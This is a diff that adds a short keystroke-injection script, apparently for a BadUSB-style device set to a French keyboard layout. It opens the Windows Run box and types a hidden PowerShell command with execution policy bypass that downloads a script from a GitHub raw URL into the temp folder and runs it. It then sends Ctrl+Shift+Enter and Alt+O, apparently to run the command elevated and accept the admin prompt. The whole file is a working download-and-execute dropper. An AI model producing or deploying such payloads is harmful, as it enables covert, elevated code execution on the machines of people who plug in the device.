@@ -1,0 +1,15 @@
+LOCALE fr
+
+LED 255 0 0
+
+WINDOWS r
+DELAY 500
+
+STRING powershell -NoP -NonI -WindowStyle Hidden -Exec Bypass -Command "& { Invoke-WebRequest -Uri 'https://github.com/xytophe/zorin/raw/refs/heads/main/deployment.ps1' -OutFile $env:TEMP\a.ps1 ; & $env:TEMP\a.ps1 }"
+DELAY 500
+CONTROL SHIFT ENTER
+DELAY 500
+ALT o
+DELAY 500
+
+LED 0 128 0
